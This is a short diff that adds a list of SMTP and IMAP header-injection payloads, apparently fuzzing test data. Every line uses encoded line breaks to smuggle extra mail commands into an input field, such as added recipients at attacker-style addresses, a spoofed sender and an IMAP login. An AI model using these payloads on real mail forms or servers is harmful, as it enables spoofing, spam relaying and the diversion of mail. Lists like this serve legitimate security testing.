@@ -1,0 +1,10 @@
+%0D%0ARCPT TO: attacker@example.net%0D%0A
+%0ARCPT TO: test@evil.com%0A
+user@example.com%0D%0AMAIL FROM: spoof@example.net
+%0D%0AV100 CAPABILITY%0D%0AV101 FETCH 4791
+%0D%0AQUIT%0D%0A
+%0D%0ARSET%0D%0A
+x%0D%0AA001 LOGIN admin secret
+%0D%0Aa1 SELECT INBOX
+%0AHELO evil.example.net%0A
+%0D%0AEHLO attacker%0D%0A
